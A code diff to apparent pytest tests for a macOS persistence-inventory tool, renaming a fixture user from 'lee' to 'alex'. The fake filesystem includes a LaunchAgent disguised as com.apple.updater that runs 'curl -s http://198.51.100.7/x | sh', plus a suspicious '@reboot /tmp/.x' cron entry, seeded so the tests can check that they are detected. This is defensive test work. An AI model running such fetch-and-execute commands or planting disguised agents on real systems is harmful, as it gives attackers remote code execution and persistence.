@@ -128,10 +128,10 @@ def make_mac(tmp: Path):
     pl(r / "Library/LaunchDaemons/com.example.helper.plist", Label="com.example.helper", Program="/Library/Example/helper")
     pl(r / "Library/LaunchDaemons/com.rollcall.agent.plist", Label="com.rollcall.agent", Program="/bin/sh")
     pl(r / "Library/LaunchAgents/com.example.menu.plist", Label="com.example.menu", ProgramArguments="/Applications/Example.app/menu;--quiet")
-    pl(r / "Users/lee/Library/LaunchAgents/com.apple.updater.plist", Label="com.apple.updater", ProgramArguments="/bin/sh;-c;curl -s http://198.51.100.7/x | sh")
-    w(r / "Users/lee/.ssh/authorized_keys", f"ssh-ed25519 {KEY} lee@laptop\n")
+    pl(r / "Users/alex/Library/LaunchAgents/com.apple.updater.plist", Label="com.apple.updater", ProgramArguments="/bin/sh;-c;curl -s http://198.51.100.7/x | sh")
+    w(r / "Users/alex/.ssh/authorized_keys", f"ssh-ed25519 {KEY} alex@laptop\n")
     (r / "Users/Shared/Library/LaunchAgents").mkdir(parents=True)
-    w(r / "private/var/at/tabs/lee", "# DO NOT EDIT\nMAILTO=\"\"\n*/10 * * * * /Users/lee/bin/sync.sh\n@reboot /tmp/.x\n")
+    w(r / "private/var/at/tabs/alex", "# DO NOT EDIT\nMAILTO=\"\"\n*/10 * * * * /Users/alex/bin/sync.sh\n@reboot /tmp/.x\n")
     w(r / "etc/sudoers", "Defaults env_reset\nroot ALL = (ALL) ALL\n%admin ALL = (ALL) ALL\n")
     pl(r / "Library/Preferences/com.apple.loginwindow.plist", LoginHook="/Library/Scripts/hook.sh")
     # macOS's commands, stood in
@@ -189,10 +189,10 @@ def test_mac_list_only_when_rollcall_has_it_on(tmp_path):
     assert items[("service", "com.example.helper")]["c"] == "/Library/Example/helper"
     assert ("service", "com.rollcall.agent") not in items
     assert items[("launch", "com.example.menu")] == {"k": "launch", "n": "com.example.menu", "c": "/Applications/Example.app/menu --quiet", "x": "everyone"}
-    assert items[("launch", "com.apple.updater")]["x"] == "lee"
-    assert items[("sshkey", "lee: lee@laptop")]["c"].startswith("SHA256:") and KEY not in json.dumps(ioc)
-    assert items[("task", "/private/var/at/tabs/lee */10 * * * *")]["c"] == "/Users/lee/bin/sync.sh"
-    assert items[("task", "/private/var/at/tabs/lee @reboot")]["c"] == "/tmp/.x"
+    assert items[("launch", "com.apple.updater")]["x"] == "alex"
+    assert items[("sshkey", "alex: alex@laptop")]["c"].startswith("SHA256:") and KEY not in json.dumps(ioc)
+    assert items[("task", "/private/var/at/tabs/alex */10 * * * *")]["c"] == "/Users/alex/bin/sync.sh"
+    assert items[("task", "/private/var/at/tabs/alex @reboot")]["c"] == "/tmp/.x"
     assert items[("login", "LoginHook")]["c"] == "/Library/Scripts/hook.sh"
     assert {n for k, n in items if k == "sudo"} == {"root ALL = (ALL) ALL", "%admin ALL = (ALL) ALL"}
     assert ioc["unix"] == {"fw": True, "gatekeeper": True, "sip": True}
